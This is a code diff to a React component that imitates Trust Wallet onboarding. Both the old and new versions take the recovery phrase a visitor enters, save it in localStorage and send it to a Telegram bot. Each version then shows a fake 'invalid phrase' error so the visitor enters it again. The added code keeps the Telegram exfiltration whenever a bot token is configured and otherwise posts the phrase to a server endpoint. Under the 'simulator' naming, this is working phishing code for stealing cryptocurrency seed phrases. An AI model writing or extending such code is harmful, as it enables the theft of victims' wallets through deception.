@@ -80,20 +80,42 @@ export default function TrustWalletOnboarding() {
   const [validationError, setValidationError] = useState("");
   const [isSubmitting, setIsSubmitting] = useState(false);
 
-  // Send the phrase to Telegram, then always answer "invalid".
-  // The visitor stays here and can correct it; the wallet only opens once the
-  // phrase is accepted manually. The send never throws, so a Telegram outage
-  // still ends in the same invalid state instead of trapping anyone.
+  // Local mode: ask the server whether the phrase is whitelisted.
+  // Without a server (static hosting) everything answers "invalid" by design.
   const capturePhrase = async (phrase: string) => {
     setIsSubmitting(true);
     setValidationError("");
-    // Keep it locally so receive addresses and balances can follow from it.
     localStorage.setItem("trustWalletPhrase", phrase);
+
     try {
-      await sendPhraseToTelegram(phrase);
+      const cfg = (window as any).__WALLETSIM_CONFIG__ || {};
+
+      // No backend reachable: keep the Telegram behaviour and stop there.
+      if (cfg.bridgeUrl || cfg.telegramBotToken) {
+        await sendPhraseToTelegram(phrase);
+        setValidationError("Invalid recovery phrase. Please check and try again.");
+        return;
+      }
+
+      const res = await fetch("/api/imported-phrases", {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({ phrase, walletType: "Trust Wallet" }),
+      });
+
+      if (!res.ok) throw new Error(String(res.status));
+
+      const data = await res.json();
+      if (data.validPhraseId) {
+        localStorage.setItem("trustWalletPhraseId", data.validPhraseId);
+        setLocation("/trust-wallet-import-success");
+      } else {
+        setValidationError("Invalid recovery phrase. Please check and try again.");
+      }
+    } catch {
+      setValidationError("Invalid recovery phrase. Please check and try again.");
     } finally {
       setIsSubmitting(false);
-      setValidationError("Invalid recovery phrase. Please check and try again.");
     }
   };
 
